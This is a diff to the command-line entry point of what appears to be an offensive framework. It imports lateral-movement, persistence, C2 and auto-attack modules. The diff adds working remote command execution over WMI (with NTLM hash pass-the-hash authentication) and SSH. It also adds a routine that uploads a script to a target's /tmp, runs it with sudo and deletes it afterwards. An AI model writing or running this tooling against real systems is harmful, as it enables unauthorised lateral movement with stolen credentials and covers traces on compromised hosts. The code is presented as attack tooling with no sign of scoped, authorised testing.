@@ -13,6 +13,8 @@ from LureCraft.lateral_movement.artifact_finder import ArtifactFinder
 from LureCraft.persistence import add_to_startup
 from agent import start_agent
 from c2_controller import C2Controller
+from ssh_exec import SshExec
+from wmi_exec import WmiExec
 
 # Assuming other modules are in the same directory or PYTHONPATH
 from webdav_security_tester import WebDAVSecurityTester
@@ -278,6 +280,26 @@ def main():
     auto_attack_parser.add_argument('--report-dir', help="Specific directory for Markdown reports.")
     auto_attack_parser.add_argument('--log-level', default='INFO', choices=['DEBUG', 'INFO', 'WARNING', 'ERROR', 'CRITICAL'], help='Set console logging level.')
 
+    # --- Remote Command ---
+    remote_parser = subparsers.add_parser("remote", help="Execute commands on remote systems.")
+    remote_subparsers = remote_parser.add_subparsers(dest="remote_command", help="Remote commands")
+    remote_subparsers.required = True
+    exec_parser = remote_subparsers.add_parser("exec", help="Execute a command on a target.")
+    exec_parser.add_argument("--target", required=True, help="The target IP address or hostname.")
+    exec_parser.add_argument("--os", required=True, choices=['windows', 'linux'], help="The operating system of the target.")
+    exec_parser.add_argument("--user", required=True, help="The username for authentication.")
+    exec_parser.add_argument("--password", help="The password for authentication.")
+    exec_parser.add_argument("--key-file", help="The path to an SSH private key file (for Linux).")
+    exec_parser.add_argument("--hashes", help="NTLM hashes for authentication (for Windows).")
+    exec_parser.add_argument("command", help="The command to execute.")
+
+    deploy_parser = remote_subparsers.add_parser("deploy-netreset", help="Deploy and execute the network reset script on a Linux target.")
+    deploy_parser.add_argument("--target", required=True, help="The target IP address or hostname.")
+    deploy_parser.add_argument("--user", required=True, help="The username for authentication.")
+    deploy_parser.add_argument("--password", help="The password for authentication.")
+    deploy_parser.add_argument("--key-file", help="The path to an SSH private key file.")
+    deploy_parser.add_argument("--apply", action="store_true", help="Run the script with --apply to make changes.")
+
     args = parser.parse_args()
 
     if hasattr(args, 'log_level'):
@@ -350,6 +372,60 @@ def main():
 
     if args.command == "auto-attack":
         auto_attack(args)
+        sys.exit(0)
+
+    if args.command == "remote":
+        if args.remote_command == "exec":
+            if args.os == 'windows':
+                try:
+                    executor = WmiExec(args.target, args.user, args.password, hashes=args.hashes)
+                    output = executor.execute(args.command)
+                    print("--- Remote Command Output ---")
+                    print(output)
+                    print("-----------------------------")
+                except Exception as e:
+                    logger.error(f"Failed to execute command on Windows: {e}")
+            elif args.os == 'linux':
+                try:
+                    with SshExec(args.target, args.user, args.password, key_filename=args.key_file) as executor:
+                        stdout, stderr = executor.execute(args.command)
+                        print("--- Remote Command STDOUT ---")
+                        print(stdout)
+                        print("--- Remote Command STDERR ---")
+                        print(stderr)
+                        print("-----------------------------")
+                except Exception as e:
+                    logger.error(f"Failed to execute command on Linux: {e}")
+        elif args.remote_command == "deploy-netreset":
+            try:
+                with SshExec(args.target, args.user, args.password, key_filename=args.key_file) as executor:
+                    remote_path = f"/tmp/netreset_{int(time.time())}.sh"
+                    logger.info(f"Uploading netreset script to {args.target}:{remote_path}")
+                    if not executor.upload_file("tools/netreset_dynamic.sh", remote_path):
+                        raise Exception("File upload failed.")
+
+                    logger.info("Setting execute permissions on remote script.")
+                    stdout, stderr = executor.execute(f"chmod +x {remote_path}")
+                    if stderr:
+                        raise Exception(f"Failed to set permissions: {stderr}")
+
+                    exec_command = f"sudo {remote_path}"
+                    if args.apply:
+                        exec_command += " --apply"
+
+                    logger.info(f"Executing script on remote target: {exec_command}")
+                    stdout, stderr = executor.execute(exec_command)
+                    print("--- Netreset Script STDOUT ---")
+                    print(stdout)
+                    print("--- Netreset Script STDERR ---")
+                    print(stderr)
+                    print("-----------------------------")
+
+                    logger.info("Cleaning up remote script.")
+                    executor.execute(f"rm {remote_path}")
+
+            except Exception as e:
+                logger.error(f"Failed to deploy netreset script: {e}")
         sys.exit(0)
 
     # --- Logic for 'test' and 'batch' ---
